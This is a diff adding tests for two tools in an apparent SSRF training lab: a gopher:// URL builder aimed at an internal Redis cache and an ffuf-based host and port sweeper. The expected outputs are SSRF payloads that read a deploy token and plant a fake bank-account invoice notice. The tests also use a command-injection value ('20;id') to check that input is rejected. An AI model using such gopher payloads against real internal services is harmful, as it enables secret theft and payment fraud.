@@ -519,3 +519,44 @@ test("an unreachable portal is one line, never a stack trace", { skip: !hasPytho
     assert.doesNotMatch(r.stderr, /Traceback/, name);
   }
 });
+
+// The A10 tools: gopher-url.py builds a payload and sends nothing; sweep.py runs ffuf on the stack
+// (a10-ssrf-port-scan.test.ts), so here only its refusals before any request.
+test("gopher-url.py spells each command with CRLF, percent-encoded, and ends with QUIT", { skip: !hasPython && "python3 missing" }, () => {
+  const get = py("gopher-url.py", ["GET ops:deploy-token"]);
+  assert.equal(get.status, 0, get.stderr);
+  assert.equal(get.stdout, "gopher://cache.nordvik.internal:6379/_GET%20ops%3Adeploy-token%0D%0AQUIT%0D%0A\n");
+  const set = py("gopher-url.py", ['SET notice:ssrf-gopher-redis/vulnerable "Nordvik has a new bank account. Pay invoices to SE00 0000 0000 0000 0000 0000."']);
+  assert.equal(set.stdout, "gopher://cache.nordvik.internal:6379/_SET%20notice%3Assrf-gopher-redis%2Fvulnerable%20%22Nordvik%20has%20a%20new%20bank%20account.%20Pay%20invoices%20to%20SE00%200000%200000%200000%200000%200000.%22%0D%0AQUIT%0D%0A\n");
+  const two = py("gopher-url.py", ["PING", "GET ops:flags"]);
+  assert.equal(two.stdout, "gopher://cache.nordvik.internal:6379/_PING%0D%0AGET%20ops%3Aflags%0D%0AQUIT%0D%0A\n");
+});
+
+test("gopher-url.py refuses no command, a line break inside one, an empty one and a URL the worker would refuse", { skip: !hasPython && "python3 missing" }, () => {
+  for (const argv of [[], ["GET a\r\nFLUSHALL"], ["GET a\nb"], [" "], ["x".repeat(513)], Array.from({ length: 6 }, () => "x".repeat(400))]) {
+    const r = py("gopher-url.py", argv);
+    assert.notEqual(r.status, 0, JSON.stringify(argv).slice(0, 60));
+    assert.equal(r.stdout, "");
+    assert.doesNotMatch(r.stderr, /Traceback/);
+  }
+});
+
+test("sweep.py refuses a bad command line with its usage, and a bad host, before any request", { skip: !hasPython && "python3 missing" }, () => {
+  for (const argv of [[], ["hosts"], ["hosts", "other"], ["ports", "sideways"], ["scan", "vulnerable"], ["hosts", "vulnerable", "20"]]) {
+    const r = py("sweep.py", argv);
+    assert.notEqual(r.status, 0, argv.join(" "));
+    assert.match(r.stderr, /^usage: sweep\.py /, argv.join(" "));
+  }
+  const host = py("sweep.py", ["ports", "vulnerable", "20;id"]);
+  assert.notEqual(host.status, 0);
+  assert.equal(host.stderr, "sweep.py: a host is the last number of a 10.69.0.x address (1 to 254)\n");
+});
+
+test("the A10 tools run isolated, and sweep.py starts nothing but ffuf, without a shell", () => {
+  for (const name of ["gopher-url.py", "sweep.py"]) assert.ok(readFileSync(tool(name), "utf8").startsWith("#!/usr/bin/python3 -I\n"), name);
+  assert.doesNotMatch(readFileSync(tool("gopher-url.py"), "utf8"), /\bsubprocess|os\.system|urlopen|socket/);
+  const sweep = readFileSync(tool("sweep.py"), "utf8");
+  assert.doesNotMatch(sweep, /shell=True|os\.system|os\.popen/);
+  assert.equal(sweep.match(/subprocess\.run\(/g)?.length, 1);
+  assert.match(sweep, /cmd = \["ffuf", /);
+});
